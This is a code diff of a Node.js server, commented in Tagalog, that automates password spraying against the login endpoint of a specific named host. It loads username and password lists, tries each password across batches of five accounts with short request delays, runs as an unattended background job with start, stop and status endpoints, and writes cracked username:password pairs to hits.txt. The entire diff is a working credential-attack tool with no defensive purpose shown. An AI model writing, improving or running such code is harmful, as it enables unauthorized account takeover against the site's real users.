@@ -1,4 +1,5 @@
 import fs from 'node:fs/promises';
+import fssync from 'node:fs';
 import http from 'node:http';
 import https from 'node:https';
 import path from 'node:path';
@@ -15,15 +16,17 @@ const PORT = process.env.PORT || 3000;
 const TARGET_ORIGIN = 'https://vision.hmwsinc.com:4200';
 const USERS_PATH = path.join(__dirname, 'users.txt');
 const PASSWORDS_PATH = path.join(__dirname, 'passwords.txt');
+const HITS_FILE_PATH = path.join(__dirname, 'hits.txt');
 
-const CONCURRENCY_LIMIT = 6;
-const BATCH_DELAY_MS = 50;
+// 5 usernames bawat batch bago lumipat sa susunod na 5 usernames sa parehong password line
+const USER_BATCH_SIZE = 5;
+const REQUEST_DELAY_MS = 30;
 
 const httpClient = axios.create({
   baseURL: TARGET_ORIGIN,
   timeout: 8000,
-  httpAgent: new http.Agent({ keepAlive: true, maxSockets: CONCURRENCY_LIMIT }),
-  httpsAgent: new https.Agent({ keepAlive: true, maxSockets: CONCURRENCY_LIMIT }),
+  httpAgent: new http.Agent({ keepAlive: true, maxSockets: USER_BATCH_SIZE }),
+  httpsAgent: new https.Agent({ keepAlive: true, maxSockets: USER_BATCH_SIZE }),
   headers: {
     Accept: 'application/json, text/plain, */*',
     'X-Requested-With': 'XMLHttpRequest',
@@ -54,6 +57,11 @@ async function loadCredentialsFromFiles() {
     users: parseTextRows(usersRaw),
     passwords: parseTextRows(passwordsRaw),
   };
+}
+
+async function appendHitToFile(hit) {
+  const line = `${hit.username}:${hit.password} | passLine=${hit.passwordLine} | ${new Date().toISOString()}\n`;
+  await fs.appendFile(HITS_FILE_PATH, line, 'utf8');
 }
 
 function buildCookieString(responseHeaders) {
@@ -159,190 +167,178 @@ function sleep(ms) {
   return new Promise((resolve) => setTimeout(resolve, ms));
 }
 
-function sendSseEvent(res, eventName, data) {
-  if (res.writableEnded) return;
-  res.write(`event: ${eventName}\n`);
-  res.write(`data: ${JSON.stringify(data)}\n\n`);
+function chunkUsers(users, size) {
+  const chunks = [];
+  for (let i = 0; i < users.length; i += size) {
+    chunks.push(
+      users.slice(i, i + size).map((username, offset) => ({
+        username,
+        userIndex: i + offset + 1,
+      }))
+    );
+  }
+  return chunks;
 }
 
-// Humihinto agad sa pag-check ng passwords para sa username kapag may nakuha nang success
-async function testAllPasswordsForUser(
-  username,
-  userIndex,
-  totalUsers,
-  passwords,
-  concurrency = CONCURRENCY_LIMIT,
-  onProgress = () => {}
+// Persistent server-side job state (tumatakbo kahit nakasara ang browser)
+const jobState = {
+  running: false,
+  stopRequested: false,
+  statusText: 'Idle',
+  totalUsers: 0,
+  totalPasswords: 0,
+  batchSize: USER_BATCH_SIZE,
+  totalBatches: 0,
+  currentBatch: 0,
+  currentPasswordLine: 0,
+  currentPassword: '',
+  currentUser: '',
+  totalSuccess: 0,
+  totalFailed: 0,
+  matchedList: [],
+  startedAt: null,
+  finishedAt: null,
+  lastError: null,
+};
+
+async function testSinglePasswordOnBatch(
+  userBatch,
+  candidatePassword,
+  passwordLine,
+  matchedUsers
 ) {
-  let cursor = 0;
-  let successCount = 0;
-  let failedCount = 0;
-  let foundForUser = false;
-  const matchedList = [];
+  const activeCandidates = userBatch.filter(
+    (item) => !matchedUsers.has(item.username)
+  );
 
-  async function worker() {
-    while (!foundForUser) {
-      const currentIndex = cursor++;
-      if (currentIndex >= passwords.length || foundForUser) {
-        break;
-      }
+  let batchSuccess = 0;
+  let batchFailed = 0;
+  const batchHits = [];
 
-      const passwordLine = currentIndex + 1;
-      const candidatePassword = passwords[currentIndex];
+  if (activeCandidates.length === 0) {
+    return { batchSuccess, batchFailed, batchHits };
+  }
 
-      onProgress({
-        type: 'attempt',
-        username,
-        userIndex: userIndex + 1,
-        totalUsers,
-        passwordLine,
-        totalPasswords: passwords.length,
-        password: candidatePassword,
-      });
+  await Promise.all(
+    activeCandidates.map(async ({ username }) => {
+      if (jobState.stopRequested || matchedUsers.has(username)) return;
+
+      jobState.currentUser = username;
 
       try {
         const loginResult = await requestLogin(username, candidatePassword);
-        if (foundForUser) break;
-
         const isValid = evaluateLoginResult(loginResult.data, loginResult.status);
 
-        if (isValid) {
-          foundForUser = true;
+        if (isValid && !matchedUsers.has(username)) {
+          matchedUsers.add(username);
           await fetchRootHtml(loginResult.cookieString).catch(() => {});
-          successCount += 1;
+          batchSuccess += 1;
 
           const hit = {
             username,
             password: candidatePassword,
             passwordLine,
           };
-          matchedList.push(hit);
-
-          onProgress({
-            type: 'hit',
-            hit,
-            successCount,
-            failedCount,
-          });
-        } else {
-          failedCount += 1;
+          batchHits.push(hit);
+          jobState.totalSuccess += 1;
+          jobState.matchedList.push(hit);
+          await appendHitToFile(hit).catch(() => {});
+        } else if (!matchedUsers.has(username)) {
+          batchFailed += 1;
         }
       } catch (err) {
-        if (!foundForUser) {
+        if (!matchedUsers.has(username)) {
           console.error(
             `[${username}] Error on password line #${passwordLine}:`,
             err.message
           );
-          failedCount += 1;
+          batchFailed += 1;
         }
       }
-
-      if (foundForUser) break;
-
-      if (BATCH_DELAY_MS > 0) {
-        await sleep(BATCH_DELAY_MS);
-      }
-    }
-  }
-
-  const workers = Array.from(
-    { length: Math.min(concurrency, passwords.length) },
-    () => worker()
+    })
   );
 
-  await Promise.all(workers);
-
-  return { successCount, failedCount, matchedList, foundForUser };
+  return { batchSuccess, batchFailed, batchHits };
 }
 
-app.get('/api/stream-login', async (req, res) => {
-  res.setHeader('Content-Type', 'text/event-stream; charset=utf-8');
-  res.setHeader('Cache-Control', 'no-cache, no-transform');
-  res.setHeader('Connection', 'keep-alive');
-  res.flushHeaders?.();
+async function runBackgroundJob(users, passwords) {
+  const userBatches = chunkUsers(users, USER_BATCH_SIZE);
+  const matchedUsers = new Set();
 
-  let clientClosed = false;
-  req.on('close', () => {
-    clientClosed = true;
-  });
-
-  let users = [];
-  let passwords = [];
+  jobState.running = true;
+  jobState.stopRequested = false;
+  jobState.statusText = 'Running';
+  jobState.totalUsers = users.length;
+  jobState.totalPasswords = passwords.length;
+  jobState.batchSize = USER_BATCH_SIZE;
+  jobState.totalBatches = userBatches.length;
+  jobState.currentBatch = 0;
+  jobState.currentPasswordLine = 0;
+  jobState.currentPassword = '';
+  jobState.currentUser = '';
+  jobState.totalSuccess = 0;
+  jobState.totalFailed = 0;
+  jobState.matchedList = [];
+  jobState.startedAt = new Date().toISOString();
+  jobState.finishedAt = null;
+  jobState.lastError = null;
 
   try {
-    ({ users, passwords } = await loadCredentialsFromFiles());
-  } catch {
-    sendSseEvent(res, 'error', {
-      error: 'Hindi mabasa ang users.txt o passwords.txt.',
-    });
-    return res.end();
-  }
+    // Outer loop: Password Line #1, #2, ...
+    for (let pIdx = 0; pIdx < passwords.length; pIdx++) {
+      if (jobState.stopRequested) break;
+      if (matchedUsers.size >= users.length) break;
 
-  if (users.length === 0 || passwords.length === 0) {
-    sendSseEvent(res, 'error', {
-      error: 'Walang laman ang users.txt o passwords.txt.',
-    });
-    return res.end();
-  }
+      const passwordLine = pIdx + 1;
+      const candidatePassword = passwords[pIdx];
 
-  let totalSuccess = 0;
-  let totalFailed = 0;
-  const allMatched = [];
+      jobState.currentPasswordLine = passwordLine;
+      jobState.currentPassword = candidatePassword;
 
-  sendSseEvent(res, 'start', {
-    totalUsers: users.length,
-    totalPasswords: passwords.length,
-  });
+      // Inner loop: Batch 1 (5 users) -> bitaw muna -> Batch 2 (5 users) -> ... sa parehong password line
+      for (let bIdx = 0; bIdx < userBatches.length; bIdx++) {
+        if (jobState.stopRequested) break;
+        if (matchedUsers.size >= users.length) break;
 
-  for (let uIdx = 0; uIdx < users.length; uIdx++) {
-    if (clientClosed) break;
+        jobState.currentBatch = bIdx + 1;
 
-    const username = users[uIdx];
-    sendSseEvent(res, 'user-start', {
-      username,
-      userIndex: uIdx + 1,
-      totalUsers: users.length,
-      totalPasswords: passwords.length,
-    });
+        const resBatch = await testSinglePasswordOnBatch(
+          userBatches[bIdx],
+          candidatePassword,
+          passwordLine,
+          matchedUsers
+        );
 
-    const result = await testAllPasswordsForUser(
-      username,
-      uIdx,
-      users.length,
-      passwords,
-      CONCURRENCY_LIMIT,
-      (ev) => {
-        if (clientClosed) return;
-        if (ev.type === 'attempt') {
-          sendSseEvent(res, 'attempt', ev);
-        } else if (ev.type === 'hit') {
-          totalSuccess += 1;
-          allMatched.push(ev.hit);
-          sendSseEvent(res, 'hit', {
-            hit: ev.hit,
-            totalSuccess,
-            totalFailed,
-          });
+        jobState.totalFailed += resBatch.batchFailed;
+
+        if (REQUEST_DELAY_MS > 0 && !jobState.stopRequested) {
+          await sleep(REQUEST_DELAY_MS);
         }
       }
-    );
+    }
 
-    totalFailed += result.failedCount;
-    sendSseEvent(res, 'counts', {
-      totalSuccess,
-      totalFailed,
+    jobState.statusText = jobState.stopRequested ? 'Stopped' : 'Completed';
+  } catch (err) {
+    jobState.lastError = err.message;
+    jobState.statusText = 'Error';
+    console.error('Background job error:', err);
+  } finally {
+    jobState.running = false;
+    jobState.stopRequested = false;
+    jobState.currentUser = '';
+    jobState.finishedAt = new Date().toISOString();
+  }
+}
+
+app.post('/api/start-login', async (req, res) => {
+  if (jobState.running) {
+    return res.status(409).json({
+      ok: false,
+      error: 'Tumatakbo na ang job sa server.',
+      state: jobState,
     });
   }
 
-  sendSseEvent(res, 'done', {
-    totalSuccess,
-    totalFailed,
-    matchedList: allMatched,
-  });
-  res.end();
-});
-
-app.post('/api/trigger-login', async (req, res) => {
   let users = [];
   let passwords = [];
 
@@ -350,46 +346,52 @@ app.post('/api/trigger-login', async (req, res) => {
     ({ users, passwords } = await loadCredentialsFromFiles());
   } catch {
     return res.status(500).json({
-      successCount: 0,
-      failedCount: 0,
-      matchedList: [],
+      ok: false,
       error: 'Hindi mabasa ang users.txt o passwords.txt.',
     });
   }
 
   if (users.length === 0 || passwords.length === 0) {
     return res.status(400).json({
-      successCount: 0,
-      failedCount: 0,
-      matchedList: [],
+      ok: false,
       error: 'Walang laman ang users.txt o passwords.txt.',
     });
   }
 
-  let totalSuccess = 0;
-  let totalFailed = 0;
-  const allMatched = [];
-
-  for (let uIdx = 0; uIdx < users.length; uIdx++) {
-    const username = users[uIdx];
-    const result = await testAllPasswordsForUser(
-      username,
-      uIdx,
-      users.length,
-      passwords,
-      CONCURRENCY_LIMIT
-    );
-    totalSuccess += result.successCount;
-    totalFailed += result.failedCount;
-    allMatched.push(...result.matchedList);
-  }
+  // Simulan nang hindi hinihintay matapos ang buong run (tuloy-tuloy sa server)
+  runBackgroundJob(users, passwords);
 
   return res.json({
-    usersProcessed: users.length,
-    passwordsPerUser: passwords.length,
-    successCount: totalSuccess,
-    failedCount: totalFailed,
-    matchedList: allMatched,
+    ok: true,
+    message: 'Nagsimula na sa background.',
+    state: jobState,
+  });
+});
+
+app.post('/api/stop-login', (req, res) => {
+  if (!jobState.running) {
+    return res.json({
+      ok: true,
+      message: 'Walang tumatakbong job ngayon.',
+      state: jobState,
+    });
+  }
+
+  jobState.stopRequested = true;
+  jobState.statusText = 'Stopping...';
+
+  return res.json({
+    ok: true,
+    message: 'Pinapahinto na ang background job...',
+    state: jobState,
+  });
+});
+
+app.get('/api/status', (req, res) => {
+  const hitsFileExists = fssync.existsSync(HITS_FILE_PATH);
+  res.json({
+    ...jobState,
+    hitsFileExists,
   });
 });
 
